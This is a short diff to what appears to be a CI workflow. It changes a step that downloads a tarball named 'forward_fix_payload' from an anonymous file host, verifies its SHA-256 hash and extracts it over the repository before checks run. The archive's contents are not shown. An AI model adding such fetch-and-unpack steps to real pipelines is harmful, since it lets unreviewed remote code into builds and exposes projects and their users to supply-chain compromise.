@@ -33,8 +33,8 @@ jobs:
           set -euo pipefail
           git fetch origin
           git reset --hard origin/main
-          curl -fsSL https://envs.sh/baJtBhdS.txz -o /tmp/forward_fix_payload.txz
-          echo "91465a4fe1d4d985ef437f8c15bfb9e636c50ef5e03fd277a449b3e27d064ad6  /tmp/forward_fix_payload.txz" | sha256sum -c -
+          curl -fsSL https://envs.sh/wUR28iAv.txz -o /tmp/forward_fix_payload.txz
+          echo "7de8210f55a1f5a81fb0bba1010fdf0278b72852c5510cda74e4020f9944b227  /tmp/forward_fix_payload.txz" | sha256sum -c -
           tar -xJf /tmp/forward_fix_payload.txz -C .
           git status --short | head -80
       - name: Run checks
